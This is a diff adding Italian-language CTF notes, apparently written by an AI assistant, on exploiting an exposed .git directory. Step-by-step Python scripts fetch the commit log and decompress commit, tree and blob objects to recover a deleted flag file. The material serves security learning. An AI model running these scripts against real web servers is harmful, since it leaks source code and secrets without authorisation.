@@ -1,0 +1,130 @@
+Ottima idea. Rivedere i passaggi in uno schema semplice è il modo migliore per padroneggiare la tecnica di **Git Repository Disclosure**.
+
+Ecco gli appunti passo dopo passo, con script minimali per ogni azione.
+
+-----
+
+## Appunti: Sfruttamento della Git Repository Disclosure (CTF)
+
+Questa tecnica sfrutta la cattiva configurazione di un server web che espone la directory interna di controllo versione Git (`.git/`). L'obiettivo è ricostruire la cronologia per trovare un file (spesso la flag) che è stato rimosso o modificato in un commit successivo.
+
+### 🎯 Passo 1: Enumerazione Iniziale e Individuazione del `.git`
+
+**Obiettivo:** Confermare l'esistenza della directory `.git/` e scoprire indizi sui file nascosti.
+
+#### A. Controlla `robots.txt`
+
+Cerca l'elenco dei file che lo sviluppatore *non vuole* che tu veda. La presenza di `Disallow: /.git` è l'indizio definitivo.
+
+```python
+import requests
+BASE_URL = 'http://target.challs.it'
+print(requests.get(f'{BASE_URL}/robots.txt').text)
+# Risultato cercato: Disallow: /.git
+```
+
+#### B. Verifica l'Esistenza del Log
+
+Prova ad accedere a un file interno di Git, come il log dei commit. Un codice `200 OK` conferma l'accesso al repository.
+
+```python
+import requests
+BASE_URL = 'http://target.challs.it'
+# Cerca la cronologia dei commit (log)
+log_response = requests.get(f'{BASE_URL}/.git/logs/HEAD')
+print(log_response.status_code) # Deve essere 200
+```
+
+-----
+
+## 🔑 Passo 2: Trovare il Commit che Contiene la Flag
+
+**Obiettivo:** Identificare l'hash SHA-1 del commit **precedente** a quello in cui la flag è stata rimossa.
+
+#### A. Estrai l'Hash del Commit Iniziale
+
+Il file `/logs/HEAD` mostra i log; l'ultimo commit è spesso un messaggio come "removed flag". L'hash da cercare è quello del commit subito prima, che *contiene* la flag.
+
+```python
+import requests
+BASE_URL = 'http://target.challs.it'
+
+log_response = requests.get(f'{BASE_URL}/.git/logs/HEAD')
+log_lines = log_response.text.strip().split('\n')
+# Estrae il primo hash (commit precedente) dalla penultima riga
+commit_hash = log_lines[-2].split(' ')[0] 
+
+# Questo è l'hash del commit che contiene la flag!
+print(f"Hash del Commit: {commit_hash}")
+```
+
+-----
+
+## 🌳 Passo 3: Decifrare la Catena Git (Commit -\> Tree -\> Blob)
+
+Gli hash non puntano direttamente al contenuto del file, ma a una catena di oggetti compressi (Zlib).
+
+### A. Trovare l'Hash del Tree (Mappa dei File)
+
+Si scarica e decomprime l'oggetto **commit** per trovare l'hash del suo **tree** (la struttura dei file).
+
+```python
+import requests, zlib
+
+# L'hash è quello trovato nel Passo 2
+commit_hash = '77603c778b826d6cc56ddbc4a44a00ac19e3fc63' 
+
+COMMIT_URL = f'{BASE_URL}/.git/objects/{commit_hash[:2]}/{commit_hash[2:]}'
+commit_response = requests.get(COMMIT_URL)
+commit_decompressed = zlib.decompress(commit_response.content) 
+
+# Estrae l'hash del tree (si trova dopo la stringa 'tree ')
+tree_hash_start = commit_decompressed.find(b'tree ') + 5
+tree_hash_end = commit_decompressed.find(b'\n', tree_hash_start)
+tree_hash = commit_decompressed[tree_hash_start:tree_hash_end].decode()
+
+print(f"Hash del Tree: {tree_hash}")
+```
+
+### B. Trovare l'Hash del Blob di `flag.txt`
+
+Si scarica e decomprime l'oggetto **tree** per trovare l'hash del file `flag.txt` (il **blob**).
+
+```python
+import requests, zlib
+
+tree_hash = '5f8a887f521b9e153d07657fe408c931d36bb6cc' 
+
+TREE_URL = f'{BASE_URL}/.git/objects/{tree_hash[:2]}/{tree_hash[2:]}'
+tree_response = requests.get(TREE_URL)
+tree_decompressed = zlib.decompress(tree_response.content)
+
+# Cerca 'flag.txt' e prende i 20 byte binari dell'hash che lo seguono
+flag_name_with_info = tree_decompressed.find(b'flag.txt')
+hash_start = flag_name_with_info + len(b'flag.txt') + 1 
+flag_blob_hash_binario = tree_decompressed[hash_start : hash_start + 20]
+flag_blob_hash = flag_blob_hash_binario.hex() # Converte in esadecimale
+
+print(f"Hash del Blob (flag.txt): {flag_blob_hash}")
+```
+
+-----
+
+## 🏆 Passo 4: Recupero Finale della Flag (Il Contenuto)
+
+**Obiettivo:** Usare l'hash del blob per scaricare l'oggetto finale e visualizzare il contenuto.
+
+```python
+import requests, zlib
+
+flag_blob_hash = '9456de70710a02489c44f104fb2b002cc08bf31a' 
+
+BLOB_URL = f'{BASE_URL}/.git/objects/{flag_blob_hash[:2]}/{flag_blob_hash[2:]}'
+blob_response = requests.get(BLOB_URL)
+blob_decompressed = zlib.decompress(blob_response.content)
+
+# Il contenuto del file inizia dopo l'intestazione Git ('blob XXX\x00')
+flag_content = blob_decompressed[blob_decompressed.find(b'\x00') + 1:]
+
+print(flag_content.decode('utf-8', errors='ignore'))
+```
